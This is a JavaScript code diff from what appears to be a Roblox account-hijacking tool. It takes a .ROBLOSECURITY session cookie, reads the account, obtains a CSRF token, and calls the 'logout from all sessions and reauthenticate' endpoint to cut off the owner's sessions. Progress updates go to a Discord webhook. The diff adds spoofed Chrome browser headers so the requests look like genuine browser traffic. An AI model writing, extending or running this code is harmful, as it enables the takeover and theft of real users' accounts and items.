@@ -200,7 +200,15 @@ async function fetchAccountInfo(cookie) {
   try {
     const headers = {
       "Cookie": `.ROBLOSECURITY=_|WARNING:-DO-NOT-SHARE-THIS.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items.|_${cookie}`,
-      "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+      "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+      "Accept": "application/json",
+      "Accept-Language": "en-US,en;q=0.9",
+      "Sec-Ch-Ua": '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+      "Sec-Ch-Ua-Mobile": "?0",
+      "Sec-Ch-Ua-Platform": '"Windows"',
+      "Sec-Fetch-Dest": "empty",
+      "Sec-Fetch-Mode": "cors",
+      "Sec-Fetch-Site": "same-site"
     };
 
     const userRes = await fetchWithTimeout("https://users.roblox.com/v1/users/authenticated", { headers }, 10000);
@@ -234,21 +242,30 @@ async function performRobloxReset(cookie, webhookUrl, token) {
     "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
     "Origin": "https://www.roblox.com",
     "Referer": "https://www.roblox.com/",
-    "Content-Type": "application/json"
+    "Content-Type": "application/json",
+    "Accept": "application/json",
+    "Accept-Language": "en-US,en;q=0.9",
+    "Sec-Ch-Ua": '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+    "Sec-Ch-Ua-Mobile": "?0",
+    "Sec-Ch-Ua-Platform": '"Windows"',
+    "Sec-Fetch-Dest": "empty",
+    "Sec-Fetch-Mode": "cors",
+    "Sec-Fetch-Site": "same-site"
   };
 
   try {
-    // 1. Get CSRF
     let csrfRes = await fetchWithTimeout("https://auth.roblox.com/v2/logout", { method: "POST", headers: baseHeaders }, 15000);
     let csrfToken = csrfRes.headers.get("x-csrf-token");
 
-    if (!csrfToken) return { success: false, error: `No CSRF (Status: ${csrfRes.status})` };
+    if (!csrfToken) {
+      const bodyText = await csrfRes.text();
+      return { success: false, error: `No CSRF (Status: ${csrfRes.status}). Body: ${bodyText.slice(0, 200)}` };
+    }
 
     if (webhookUrl && token) {
       await updateDiscord(webhookUrl, token, buildEmbed("**Step 2: Killing all sessions...**"));
     }
 
-    // 2. Perform Reset
     let resetRes = await fetchWithTimeout("https://auth.roblox.com/v2/logoutfromallsessionsandreauthenticate", {
       method: "POST",
       headers: { ...baseHeaders, "x-csrf-token": csrfToken },
